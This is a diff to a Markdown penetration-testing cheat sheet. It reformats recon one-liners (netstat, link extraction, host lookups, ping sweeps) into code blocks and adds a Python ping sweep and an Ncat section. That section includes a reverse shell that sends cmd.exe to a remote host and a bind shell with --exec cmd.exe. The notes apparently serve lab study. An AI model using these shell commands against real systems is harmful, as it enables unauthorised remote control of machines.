@@ -3,21 +3,53 @@
 ## General
 
 Check if a service is running
-
-`root@kali:~# netstat -antp | grep sshd`
+```bash
+root@kali:~# netstat -antp | grep sshd
+```
 
 Pull out hyperlinks from within a webpage:
-
-`grep "href=" index.html | cut -d "/" -f 3 | grep "\." | cut -d '"' -f 1 | sort -u`
+```bash
+grep "href=" index.html | cut -d "/" -f 3 | grep "\." | cut -d '"' -f 1 | sort -u
+```
 
 Output it to a file:
-
-`cat index.html | grep -o 'http://[^"]*' | cut -d "/" -f 3 | sort -u > list.txt`
-
-`for url in $(cat list.txt); do host $url; done `
+```bash
+cat index.html | grep -o 'http://[^"]*' | cut -d "/" -f 3 | sort -u > list.txt
+`for url in $(cat list.txt); do host $url; done
+```
 
 Bash-loop one-liner: (Add an '&' at the end of the line to background each loop to speed it up)
-
-`for targets in $(echo x.x.x.{0..255} | tr ' ' '\n'); do ping -c 2 $targets; done `
+```bash
+for targets in $(echo x.x.x.{0..255} | tr ' ' '\n'); do ping -c 2 $targets; done
+```
 
 Basic python loop:
+```python
+#!/usr/bin/python
+import subprocess
+
+target_range = "10.11.1."
+
+for x in range(1,254):
+	address_list = target_range + str(x)
+	res = subprocess.call(['ping', '-c', '1', address_list])
+	
+	print address_list
+```
+
+### Ncat
+
+Connect:
+```bash
+ncat -nve cmd.exe 10.11.0.37 444 --ssl 
+```
+
+Listen:
+```bash
+ncat -vl 444 --ssl  
+```
+
+Restrict IP connection
+```bash
+ncat --exec cmd.exe --allow x.x.x.x -vln 444 --ssl  
+```
